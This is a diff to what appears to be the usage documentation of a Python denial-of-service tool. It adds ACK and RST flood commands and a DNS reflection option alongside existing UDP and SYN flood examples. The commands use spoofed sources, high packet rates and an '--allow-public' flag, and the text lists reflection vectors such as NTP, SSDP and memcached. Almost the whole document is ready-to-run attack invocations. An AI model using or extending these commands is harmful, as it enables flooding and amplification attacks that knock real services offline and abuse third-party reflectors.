@@ -86,10 +86,19 @@ sudo python3 ddos.py attack udp-flood -t 203.0.113.10 -p 9999 -r 100000 \
 sudo python3 ddos.py attack syn-flood -t 203.0.113.10 -p 443 -r 100000 \
   --spoof --threads 8 --allow-public
 
+# Stateless TCP ACK / RST floods
+sudo python3 ddos.py attack ack-flood -t 203.0.113.10 -p 80 -r 200000 \
+  --spoof --threads 8 --allow-public
+sudo python3 ddos.py attack rst-flood -t 203.0.113.10 -p 80 -r 200000 \
+  --spoof --threads 8 --allow-public
+
 # Real DNS reflection: victim is the spoofed source, reflector receives queries
+# --qname appends a random label to a victim-owned suffix
 sudo python3 ddos.py attack amplification -t 203.0.113.10 \
-  -r 198.51.100.53 --service dns --rate 50000 --allow-public
+  -r 198.51.100.53 --service dns --qname victim.example --rate 50000 --allow-public
 ```
+
+Packet vectors: SYN, ACK, RST, UDP, ICMP and DNS/NTP/SSDP/memcached reflection.
 
 `--batch` controls `sendmmsg` batch size (0 = auto). `--threads` is worker
 processes, not threads. `--source-ip` pins a spoof source.
